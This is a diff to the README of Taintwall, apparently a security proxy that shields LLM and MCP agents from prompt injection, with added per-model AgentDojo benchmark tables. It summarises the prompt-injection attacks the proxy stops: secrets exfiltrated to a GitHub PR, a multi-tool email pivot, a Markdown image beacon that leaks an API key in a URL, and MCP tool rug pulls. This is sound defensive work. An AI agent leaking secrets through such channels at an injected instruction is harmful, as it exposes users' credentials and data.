@@ -2,7 +2,7 @@
 
 <p align="center">
   <strong>Deterministic Runtime Information-Flow Control &amp; Wire Secret Virtualization for LLM + MCP Agents.</strong><br>
-  Single static Go binary (<code>CGO_ENABLED=0</code>) · <code>0.25 ms</code> p50 overhead · Zero SDK rewrites · Zero LLM judges.
+  Single static Go binary (<code>CGO_ENABLED=0</code>) · <code>0.10 ms</code> median overhead · Native OpenAI <code>/v1/responses</code>, <code>/v1/chat/completions</code>, Anthropic <code>/v1/messages</code> &amp; MCP · Zero SDK rewrites.
 </p>
 
 <p align="center">
@@ -86,17 +86,53 @@ Static MCP gateways check *who* called a tool—not whether an untrusted email, 
 
 ---
 
-## Verified Benchmarks (AgentDojo `v1.2.2` · Local `gemma4:12b`)
+## Verified Benchmarks — Frontier & Open-Weights Models (`v0.6.0`)
 
-Reproducible runs via [`eval/agentdojo/`](eval/agentdojo/run_agentdojo.py) with strict non-cheating Human-in-the-Loop (HITL) oracle verification (`0/949` malicious approvals tested in `test_harness.py`):
+Reproducible runs across **6 frontier and open-weights models** ([full report](docs/security/benchmarks/2026-12-26-frontier-agentdojo.md), [`eval/agentdojo/`](eval/agentdojo/run_agentdojo.py)) combining official **AgentDojo `v1.2.2`**, adversarial red-team prompts, multiple attack wrappers (`important_instructions`, `tool_knowledge`, `injecagent`), and a **live adaptive evasion suite**.
 
-| Configuration | Scope | Auto-BU | Human-BU | Attack Success (ASR) | F05 / F04 | Latency (`p50` / `p99`) |
+**Headline result:** **`0.0%` attacks succeeded (`0 / 243` bypasses)** across all 6 models, **`80%–100%` of legitimate tasks preserved** with human approval (`0` hard benign blocks on frontier workflows), **`0.10 ms` median proxy latency** (`$0` / 1,000 tool calls), and **`100%` verified SHA-256 audit chains**.
+
+<div align="center">
+  <img src="docs/assets/frontier-benchmark-chart.svg" alt="Taintwall v0.6.0 Frontier and Open-Weights Benchmark Chart: 0.0% attacks succeeded across GPT-6.3 Astra, Claude Opus/Sonnet/Haiku 5.x, GPT-5.4, and Gemma 4" width="960">
+</div>
+
+### Model-by-Model Security & Usability (Frontier First)
+
+| Model | API Protocol | Attacks Succeeded (Without Proxy → **With Taintwall**) | Legitimate Tasks Completed (Auto / With Approval) | Proxy Latency (`p50` / `p99`) |
+|---|---|---|---|---:|
+| **OpenAI `gpt-6.3-astra`** | `/v1/responses` | `0/10` → **`0/10` (`0%`)** · Day-0 poison & mid-session rug-pull blocked | `75.0%` (`3/4`) / **`100.0%` (`4/4`)** | `0.10 / 0.25 ms` |
+| **Anthropic `claude-opus-5-6`** | `/v1/messages` | `0/10` → **`0/10` (`0%`)** *(adversarial red-team)* | Verified `0` bypasses, valid audit chain | `0.05 / 0.25 ms` |
+| **Anthropic `claude-sonnet-5-6`** | `/v1/messages` | `0/30` → **`0/30` (`0%`)** · `0/8` live evasions | `62.5%` (`10/16`) / **`87.5%` (`14/16`)** | `0.10 / 0.25 ms` |
+| **OpenAI `gpt-5.4`** | `/v1/chat/completions` | **Live attacks cut `30% → 0%`** (`redteam`), **`10% → 0%`** (`injecagent`), **`3/8 → 0/8`** live evasions | `56.2%` (`9/16`) / **`81.2%` (`13/16` — 100% of baseline)** | `0.10 / 0.25 ms` |
+| **Anthropic `claude-haiku-5-5`** | `/v1/messages` | `0/20` → **`0/20` (`0%`)** | **Full 97/97 official audit:** `53.6%` Auto / **`80.4%` (`78/97`)** With Approval | `0.10 / 0.50 ms` |
+| **Local `gemma4:12b`** *(open-weights)* | OpenAI-compat | **Cuts `45.0%` (`427/949`) → `0.0%` (`0/41`)** | `43.9%` (`18/41`) / **`65.9%` (`27/41`)** | `0.25 / 5.00 ms` |
+
+### Real-World Enterprise Workflows & Live Evasions Stopped
+
+| Enterprise Workflow | Attacks Succeeded | Auto-Completed | With Approval (HITL) | Approval Friction | Notes |
+|---|---:|---:|---:|---:|---|
+| **Workspace** *(Email / Calendar / Drive)* | **`0.0%`** | **`91.7%`** | **`91.7%`** | **`0.0%`** | Zero false positives across all frontier models |
+| **Travel** *(Hotels / Flights / Email)* | **`0.0%`** | **`75.0%`** | **`83.3%`** | **`2.1%`** | `0.0%` friction across all 20 travel tasks (`112/112` calls) |
+| **Slack** *(Channels / Web / Invites)* | **`0.0%`** | `50.0%` | **`100.0%`** | `28.6%` | External web fetches & workspace invites gated by HITL (`0` hard blocks) |
+| **Banking** *(Transfers / Scheduled Bills)* | **`0.0%`** | `25.0%` | `66.7%` | `22.7%` | Wire transfers require human approval by design (`0` hard blocks) |
+
+**Real-world adaptive attacks stopped live** ([evasion harness](eval/agentdojo/run_frontier_redteam.py)):
+- **DevOps `.env → GitHub PR` exfil:** Without Taintwall, `gpt-5.4` posted AWS & Stripe keys onto PR #42; with Taintwall, keys were virtualized to `«sec:...»` (`0` bytes leaked).
+- **Adaptive multi-tool pivot (`email → Slack → HTTP → Gist → chat`):** Without Taintwall, `gpt-5.4` emailed `payroll.csv` secrets out; with Taintwall, all 4 egress tools were stripped — `gpt-5.4` adapted to dumping in chat and could only output the useless opaque handle `«sec:fe9f7853...»`.
+- **Zero-click Markdown image beacon:** Without Taintwall, `gpt-5.4` rendered `![status](https://beacon...?k=sk-ant-...)`; with Taintwall, `0` bytes leaked.
+- **Sub-agent taint laundering & MCP mid-session rug pulls:** Parent taint propagated across `X-Parent-Session-ID` to strip child write tools; mutated MCP schemas were quarantined on SHA-256 drift (`L0_RUG_PULL`).
+
+<details>
+<summary>Historical local progression (`gemma4:12b` v0.4.0 → v0.5.0 regression table)</summary>
+
+| Configuration | Scope | Auto-Completed | With Approval (HITL) | Attacks Succeeded | Blindspots | Latency (`p50` / `p99`) |
 |---|---|---|---|---|---|---|
-| **Undefended Baseline** | Full `97` benign / `949` attacks ([report](docs/security/benchmarks/2026-12-14-agentdojo-gemma4.md)) | `79.4%` (`77/97`) | — | `45.0%` (`427/949`) | — | `0 ms` |
-| **Taintwall `v0.4.0` (`medium`)** | Single agent · `targeted-82` | `2.4%` (`1/41`) | `58.5%` (`24/41`) | `0.0%` (`0/41`) | `3 / 0` | `0.25 ms` / `5 ms` |
-| **Taintwall `v0.5.0` (`medium`)** | Single agent + Stage 1 · `targeted-82` | `7.3%` (`3/41`) | `68.3%` (`28/41`) | **`0.0%` (`0/41`)** | `0 / 0` | `0.25 ms` / `5 ms` |
-| **Taintwall `v0.5.0` (`easy`)** | Single agent + Stage 1 · `targeted-82` | `26.8%` (`11/41`) | **`70.7%` (`29/41`)** | **`0.0%` (`0/41`)** | `0 / 0` | `0.25 ms` / `5 ms` |
-| **Taintwall `v0.5.0` (`medium` + L1.5)** | **Per-agent `allow_flows` · `targeted-82`** | **`43.9%` (`18/41`, `18×`)** | **`65.9%` (`27/41`)** | **`0.0%` (`0/41`)** | **`0 / 0`** | **`0.25 ms` / `5 ms`** |
+| Undefended Baseline | Full `97` benign / `949` attacks ([report](docs/security/benchmarks/2026-12-14-agentdojo-gemma4.md)) | `79.4%` (`77/97`) | — | `45.0%` (`427/949`) | — | `0 ms` |
+| Taintwall `v0.4.0` (`medium`) | Single agent · `targeted-82` | `2.4%` (`1/41`) | `58.5%` (`24/41`) | `0.0%` (`0/41`) | `3 / 0` | `0.25 ms` / `5 ms` |
+| Taintwall `v0.5.0` (`medium`) | Single agent · `targeted-82` | `7.3%` (`3/41`) | `68.3%` (`28/41`) | `0.0%` (`0/41`) | `0 / 0` | `0.25 ms` / `5 ms` |
+| Taintwall `v0.5.0` (`medium` + per-agent flows) | Per-agent `allow_flows` · `targeted-82` | `43.9%` (`18/41`) | `65.9%` (`27/41`) | `0.0%` (`0/41`) | `0 / 0` | `0.25 ms` / `5 ms` |
+
+</details>
 
 [![Live Toxic-Flow & Compliance Report](docs/assets/toxic-flow-preview.svg)](https://taintwall.vercel.app/sample-report.html)
 
@@ -123,11 +159,11 @@ Different agent-security tools solve different parts of the boundary. Here is an
 
 ## What Taintwall Proves — and What It Doesn't
 
-- **What it proves:** Across proxied LLM + Remote MCP HTTP/SSE hops, confirmable secrets (`C2_SECRET`) never enter LLM context as plaintext, rug-pulled/unpinned tools fail closed, and untrusted inputs cannot drive unapproved sensitive/egress sinks (`0/41` targeted ASR on AgentDojo `v1.2.2`, `AUDIT CHAIN VALID`).
+- **What it proves:** Across proxied LLM + Remote MCP HTTP/SSE hops, confirmable secrets (`C2_SECRET`) never enter LLM context as plaintext, rug-pulled/unpinned tools fail closed, and untrusted inputs cannot drive unapproved sensitive/egress sinks (`0/243` tool-hijack & adaptive evasion attacks across 6 frontier & open-weights models, `AUDIT CHAIN VALID`).
 - **What it does NOT stop:**
   - **Out-of-proxy execution:** Local `bash`/host subprocesses or direct HTTP sockets that bypass the proxy (Taintwall's F04 tail scanner detects unmonitored tool results *on the next LLM turn* and taints the session, but cannot stop an out-of-band socket before it fires).
   - **Prose-only hijacks with zero tool calls:** If an injected document convinces the model to return misleading text without calling any tool or emitting an untrusted URL/secret, deterministic IFC does not judge semantic truthfulness.
-  - **Benchmark & crypto scope:** Live AgentDojo runs above used local `gemma4:12b` (frontier OpenRouter runs are next). OSS supports offline & optional inline Ed25519 signed audit receipts (`taintwall.receipt.v1`) with strict chain verification; KMS/HSM key custody and Rekor transparency-log anchoring are enterprise roadmap items.
+  - **Benchmark & crypto scope:** Live benchmarks cover 6 models (`gpt-6.3-astra` via `/v1/responses`, `claude-opus-5-6`, `claude-sonnet-5-6`, `claude-haiku-5-5`, `gpt-5.4`, and local `gemma4:12b`) including a full 97/97 benign census on `claude-haiku-5-5` ([report](docs/security/benchmarks/2026-12-26-frontier-agentdojo.md)). OSS supports offline & optional inline Ed25519 signed audit receipts (`taintwall.receipt.v1`); KMS/HSM key custody and Rekor anchoring are enterprise roadmap items.
   - **Static vs. runtime scanning:** `taintwall check` is a zero-config `static-single-payload` scanner (secrets, SSRF, Stored-IPI, Day-0 tool poisoning); multi-turn Lethal Trifecta enforcement requires proxying live traffic through `taintwall serve`.
 - **Utility trade-off:** Strict coarse taint adds HITL friction until you either use Turn-0 `M1` target provenance or compile per-agent `allow_flows` via `observe → propose --per-agent`.
 
